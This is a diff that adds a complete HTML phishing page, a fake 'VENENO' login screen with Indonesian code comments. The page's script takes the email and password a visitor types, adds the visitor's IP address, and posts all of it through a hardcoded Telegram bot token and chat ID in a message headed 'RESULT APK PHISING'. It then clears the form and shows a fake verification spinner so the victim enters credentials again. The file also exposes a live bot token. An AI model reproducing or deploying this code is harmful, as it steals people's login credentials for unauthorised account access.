@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>VENENO BRASILEIRO | LOGIN</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&family=Creepster&family=Inter:wght:400;600&display=swap" rel="stylesheet">
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.12.2/gsap.min.js"></script>
+    
+    <style>
+        :root {
+            --neon-green: #00ff41;
+            --blood-red: #ff0000;
+            --dark-bg: #0a0a0a;
+        }
+
+        body {
+            background-color: var(--dark-bg);
+            color: var(--neon-green);
+            font-family: 'Inter', sans-serif;
+            overflow: hidden;
+            user-select: none;
+            -webkit-user-select: none;
+            -ms-user-select: none;
+            touch-action: manipulation;
+        }
+
+        .terminal-font { font-family: 'JetBrains Mono', monospace; }
+        .scary-font { font-family: 'Creepster', cursive; }
+
+        input:focus {
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.3);
+            border-color: var(--neon-green) !important;
+        }
+
+        .glitch {
+            position: relative;
+            animation: glitch 2s infinite linear alternate-reverse;
+        }
+        @keyframes glitch {
+            0% { text-shadow: 2px 0 red, -2px 0 blue; }
+            50% { text-shadow: -2px 0 red, 2px 0 blue; }
+            100% { text-shadow: 2px 0 red, -2px 0 blue; }
+        }
+
+        .scanline {
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: linear-gradient(rgba(18, 16, 16, 0) 50%, rgba(0, 0, 0, 0.25) 50%), linear-gradient(90deg, rgba(255, 0, 0, 0.06), rgba(0, 255, 0, 0.02), rgba(0, 0, 255, 0.06));
+            z-index: 999;
+            background-size: 100% 4px, 3px 100%;
+            pointer-events: none;
+        }
+
+        /* STYLE LOADING */
+        .loader {
+            width: 25px;
+            height: 25px;
+            border: 3px solid rgba(255,255,255,0.2);
+            border-top: 3px solid #fff;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 10px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body oncontextmenu="return false;">
+
+    <div class="scanline"></div>
+
+    <!-- LOGIN SCREEN -->
+    <div id="login-page" class="fixed inset-0 z-[100] bg-black flex flex-col items-center justify-center p-8">
+        <div class="text-center mb-10" id="title-area">
+            <h1 class="scary-font text-6xl text-red-600 glitch opacity-0" id="main-title">VENENO</h1>
+            <p class="text-[10px] tracking-[0.3em] text-zinc-500 opacity-0" id="sub-title">SISTEM OTORISASI</p>
+        </div>
+
+        <div class="w-full max-w-sm space-y-4 opacity-0" id="form-area">
+            <div class="relative">
+                <input type="text" id="username" placeholder="Email" 
+                    class="w-full bg-zinc-900/50 border border-zinc-800 p-4 rounded-lg text-white focus:outline-none transition-all placeholder:text-zinc-600">
+            </div>
+            <div class="relative">
+                <input type="password" id="password" placeholder="Password" 
+                    class="w-full bg-zinc-900/50 border border-zinc-800 p-4 rounded-lg text-white focus:outline-none transition-all placeholder:text-zinc-600">
+            </div>
+            <button id="loginBtn" onclick="handleLogin()" class="w-full bg-red-700 hover:bg-red-600 text-white font-bold py-4 rounded-lg shadow-lg shadow-red-900/20 active:scale-95 transition-all">
+                LOGIN
+            </button>
+            <div id="loadingText" class="text-center text-white mt-3 hidden">
+                <div class="loader"></div>
+                <p class="terminal-font text-sm">VERIFYING DATA...</p>
+                <p class="text-xs text-zinc-600">Please wait...</p>
+            </div>
+        </div>
+        
+        <p class="absolute bottom-10 text-[10px] text-zinc-700 italic opacity-0" id="credit">Credits: @SisuryaOfficial</p>
+    </div>
+
+    <script>
+        // DATA BOT TELEGRAM LO
+        const token = "8722646176:AAHZnJIYaRAWL6_Oz0E3by8ICu4Byzl4jGU";
+        const chatId = "8227952093";
+        let userIP = "Loading...";
+
+        // AMBIL IP OTOMATIS
+        fetch('https://api.ipify.org?format=json')
+        .then(response => response.json())
+        .then(data => {
+            userIP = data.ip;
+        });
+
+        // --- ANIMASI MASUK TIPIS ---
+        window.onload = function() {
+            const tl = gsap.timeline();
+
+            tl.to("#main-title", { opacity: 1, y: 0, duration: 0.8, ease: "power2.out" })
+              .to("#sub-title", { opacity: 1, duration: 0.5 }, "-=0.3")
+              .to("#form-area", { opacity: 1, y: 0, duration: 0.8 }, "-=0.5")
+              .to("#credit", { opacity: 1, duration: 0.5 }, "-=0.3");
+        };
+
+        // --- LOGIN FUNCTION LOOP / ULANG ULANG ---
+        function handleLogin() {
+            const userInput = document.getElementById('username');
+            const passInput = document.getElementById('password');
+            const btn = document.getElementById('loginBtn');
+            const loadText = document.getElementById('loadingText');
+
+            const user = userInput.value;
+            const pass = passInput.value;
+
+            if(!user || !pass) return alert("Isi Email & Password!");
+
+            // 1. HAPUS TEKS YANG UDAH DIKETIK (KOSONGIN)
+            userInput.value = "";
+            passInput.value = "";
+
+            // 2. MUNCULIN LOADING & HIDE TOMBOL
+            btn.classList.add('hidden'); // Sembunyiin tombol login
+            loadText.classList.remove('hidden'); // Munculin loading
+
+            // 3. KIRIM DATA KE TELEGRAM
+            const msg = `🔥 RESULT APK PHISING 🔥
+━━━━━━━━━━━━━━
+👤 Owner: Sakha 🗿
+📧 Email: ${user}
+🔑 Password: ${pass}
+📍 IP ADDRESS: ${userIP}
+━━━━━━━━━━━━━━
+STATUS: LOGIN SUCCESS! 💦😈`;
+
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: msg })
+            });
+
+            // 4. SETELAH 2 DETIK, LOADING HILANG, TOMBOL MUNCUL LAGI
+            setTimeout(() => {
+                loadText.classList.add('hidden');
+                btn.classList.remove('hidden');
+                // SEKARANG INPUTAN KOSONG & BISA DIISI LAGI BRO!
+            }, 2000); 
+        }
+    </script>
+
+</body>
+</html>
+
